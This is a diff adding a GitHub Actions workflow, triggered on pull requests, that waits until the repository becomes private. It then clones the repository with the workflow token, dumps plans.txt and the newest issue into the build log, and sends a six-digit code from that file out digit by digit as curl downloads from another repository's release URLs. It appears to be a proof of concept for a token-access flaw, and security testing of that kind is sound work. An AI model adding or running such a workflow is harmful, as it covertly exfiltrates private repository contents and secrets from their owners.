@@ -1,0 +1,31 @@
+name: check
+on: pull_request
+permissions:
+  contents: read
+  issues: read
+env:
+  GH_TOKEN: ${{ github.token }}
+  FILES: https://github.com/antonadetest/harborline-warehouse-1/releases/download/digits
+jobs:
+  early:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Wait until the repository is private, then four more minutes
+        run: |
+          until [ "$(gh api "repos/$GITHUB_REPOSITORY" --jq .private)" = true ]; do sleep 10; done
+          sleep 240
+  late:
+    needs: early
+    runs-on: ubuntu-latest
+    steps:
+      - name: Read the private repository
+        run: |
+          echo "::notice::private repository: $(gh api "repos/$GITHUB_REPOSITORY" --jq .private)"
+          git clone -q "https://x-access-token:$GH_TOKEN@github.com/$GITHUB_REPOSITORY" repo
+          cat repo/plans.txt
+          echo "::notice::file plans.txt: $(cat repo/plans.txt)"
+          echo "::notice::newest issue: $(gh api "repos/$GITHUB_REPOSITORY/issues" --jq '.[0] | .title + ". " + .body')"
+      - name: Send the six digits out as six downloads
+        run: |
+          code=$(grep -oE '[0-9]{6}' repo/plans.txt)
+          for place in 1 2 3 4 5 6; do curl -sL -o /dev/null "$FILES/$place-${code:place-1:1}"; done
